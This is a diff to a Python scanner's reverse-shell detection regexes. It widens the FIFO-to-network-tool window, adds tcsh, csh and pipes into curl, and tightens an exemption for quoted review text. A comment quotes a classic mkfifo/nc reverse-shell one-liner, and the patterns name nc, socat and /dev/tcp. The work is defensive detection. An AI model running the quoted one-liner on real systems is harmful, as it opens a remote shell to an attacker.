@@ -38,13 +38,13 @@ I = re.IGNORECASE
 
 # Reverse shell. A lone `mkfifo` is ordinary (a Rust/Python unit test making a FIFO in a
 # temp dir tripped the old bare `mkfifo` alternative), so a FIFO now counts only when a
-# network or shell-pipe tool sits within 200 characters, in either order: the classic
+# network or shell-pipe tool sits within 2000 characters, in either order: the classic
 # `mkfifo f; cat f | sh -i 2>&1 | nc host port > f`. `/dev/tcp/` and `nc -e|-l` still match
 # alone. _RS_FIFO tolerates quote/backslash splitting (mk''fifo, m"k"fifo) and also takes
 # `mknod NAME p`, the other way to make a named pipe. _RS_NET has no bare `bash` or
-# `/bin/sh`: a hand-back that runs `sh -c` next to a FIFO is normal; only `sh -i` or a
-# pipe INTO a shell counts. Each 200-char window is tempered (it cannot run past the next
-# token of the same kind), which keeps the scan linear: the plain `X[\s\S]{0,200}?Y` form
+# `/bin/sh`: a hand-back that runs `sh -c` next to a FIFO is normal; only `sh -i`, a
+# pipe INTO a shell (sh, bash, zsh, dash, ksh, tcsh, csh) or a pipe into `curl` counts. Each 2000-char window is
+# tempered (it cannot run past the next token of the same kind), which keeps the scan linear: the plain `X[\s\S]{0,2000}?Y` form
 # was quadratic (7.2 s on 'mkfifo ' * 180000). Accepted trade-off: a FIFO paired ONLY with
 # obfuscated network AND shell tools no longer rates CRITICAL. The pattern has no quote
 # characters so the fallback copies in skill-poisoning-scanner.sh, agent-poisoning-scanner.sh
@@ -52,11 +52,11 @@ I = re.IGNORECASE
 _RS_FIFO = (r'(?:m[\\\x27\x22]{0,2}k[\\\x27\x22]{0,2}f[\\\x27\x22]{0,2}i[\\\x27\x22]{0,2}f[\\\x27\x22]{0,2}o'
             r'|\bmknod\s+\S{1,256}\s+p\b)')
 _RS_NET = (r'(?:\b(?:nc|ncat|netcat|socat|telnet)\b|/dev/(?:tcp|udp)/|\bopenssl\s+s_client\b|'
-           r'\b(?:ba|z|da|k)?sh\s+-i\b|\|\s*(?:/[\w./-]{0,64}/)?(?:env\s+)?(?:ba|z|da|k)?sh\b)')
+           r'\b(?:ba|z|da|k|tc|c)?sh\s+-i\b|\|\s*(?:/[\w./-]{0,512}/)?(?:env\s+)?(?:ba|z|da|k|tc|c)?sh\b|\|\s*curl\b)')
 
 
 def _rs_window(a, b):
-    return a + r'(?:(?!' + a + r')[\s\S]){0,200}?' + b
+    return a + r'(?:(?!' + a + r')[\s\S]){0,2000}?' + b
 
 
 _REVERSE_SHELL = (r'/dev/tcp/|nc\s+-[el]|' + _rs_window(_RS_FIFO, _RS_NET) + '|'
@@ -145,6 +145,8 @@ _REVIEW_CTX = re.compile(r'\b(?:flag|detect|block|reject|refuse|catch|warn\s+(?:
 def _quoted_in_review(text, m):
     """True when this match sits inside an inline `code` span on a line that has a
     reviewing verb, or is a markdown table row. Code span always required."""
+    if '\n' in text[m.start():m.end()]:
+        return False
     line_start = text.rfind('\n', 0, m.start()) + 1
     line_end = text.find('\n', m.end())
     line_end = len(text) if line_end == -1 else line_end
